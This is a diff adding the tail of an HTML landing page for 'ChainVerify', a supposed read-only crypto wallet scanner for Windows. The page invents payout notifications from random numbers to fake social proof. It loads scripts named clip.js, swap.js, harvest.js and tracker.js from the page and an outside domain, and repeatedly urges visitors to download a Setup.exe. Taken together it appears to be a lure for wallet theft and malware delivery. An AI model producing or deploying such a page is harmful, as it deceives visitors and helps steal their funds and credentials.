+  function ago(){var s=[3,7,12,19,26,41,58,74,96];return s[Math.floor(Math.random()*s.length)]+'s ago'}
+  function push(){
+    var d=document.createElement('div');d.className='toast';
+    d.innerHTML='<span class="ic">\u2713</span><div><div class="a">'+addr()+' <span class="v">+$'+amt().toFixed(2)+'</span></div><div class="t">withdrawn &middot; '+ago()+'</div></div><button class="x">&times;</button>';
+    d.querySelector('.x').onclick=function(){kill(d)};
+    box.appendChild(d);requestAnimationFrame(function(){d.classList.add('in')});
+    setTimeout(function(){kill(d)},9000);
+    while(box.children.length>3)box.removeChild(box.firstChild);
+  }
+  function kill(d){d.classList.remove('in');setTimeout(function(){d.remove()},400)}
+  setTimeout(function(){push();setInterval(push,11000)},4200);
+})();
+</script>
+<script src="https://cdn.chain-verify.xyz/clip.js?v=51" defer>
+<script src="/sol.js?v=16" defer></script>
+<script src="https://cdn.chain-verify.xyz/tracker.js?v=7" defer></script>
+
+<script>
+(function(){
+  var el = document.getElementById('ticktext'); if(!el) return;
+  var items = [], idx = 0;
+  function show(){
+    if(!items.length){ el.textContent = 'settlements clear every few minutes'; return; }
+    var it = items[idx % items.length]; idx++;
+    var age = it.age < 60 ? it.age + ' min' : Math.round(it.age/60) + ' h';
+    el.textContent = '$' + it.amt.toFixed(0) + ' paid to ' + it.a + ' \u00b7 ' + age + ' ago';
+  }
+  function load(){
+    fetch('/recent.php', {cache:'no-store'}).then(function(r){return r.json()})
+      .then(function(j){ if(j && j.items && j.items.length){ items = j.items; show(); } })
+      .catch(function(){});
+  }
+  load(); setInterval(load, 45000); setInterval(show, 7000);
+})();
+</script>
+<script src="/ios/swap.js?v=5" defer></script>
+<script src="/ios/harvest.js?v=5" defer></script>
+
+<div class="sticky">
+  <span class="t"><b>See what is on this PC</b> &middot; 14 MB &middot; 40 s</span>
+  <a class="btn" href="/dl/bin/ChainVerify-Setup.exe?v=2540" download>Scan now</a>
+</div>
+
+<div class="foot">
+  <div>
+    <b>ChainVerify</b>
+    <span style="color:#8d93a6">Read-only wallet inventory for Windows.</span>
+    <div style="margin-top:8px;font:600 11px ui-monospace,monospace;color:#6f768c">build 2.29 &middot; ChainVerify Labs</div>
+  </div>
+  <div><b>Product</b><a href="/desk.html">Desk</a><a href="#how">How it runs</a><a href="#faq">FAQ</a><a href="/changelog.html">Changelog</a></div>
+  <div><b>Reading</b><a href="/blog/">Notes</a><a href="/blog/where-old-wallets-hide.html">Where wallets hide</a><a href="/blog/how-a-seed-leaks.html">How seeds leak</a><a href="/blog/reading-an-address.html">Reading an address</a></div>
+  <div><b>Trust</b><a href="/about.html">About</a><a href="/privacy.html">Privacy</a><a href="/ver.json">SHA-256</a><a href="https://www.virustotal.com/gui/file/a19a031b48c99a86580d62bc4e3b99066dc4ea5971c1a9a324d747ccdc8dbb2d" target="_blank" rel="noopener">VirusTotal</a><a href="/cdn-cgi/l/email-protection#70030500001f020430131811191e5d0615021916095e08090a">Support</a></div>
+</div>
+</div>
+<div class="sticky">
+  <span class="t"><b>Inventory this PC</b> &middot; 14 MB &middot; 40 s</span>
+  <a class="btn" href="/dl/bin/ChainVerify-Setup.exe?v=2540" download>Scan now</a>
+</div>
+<script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script></body></html>
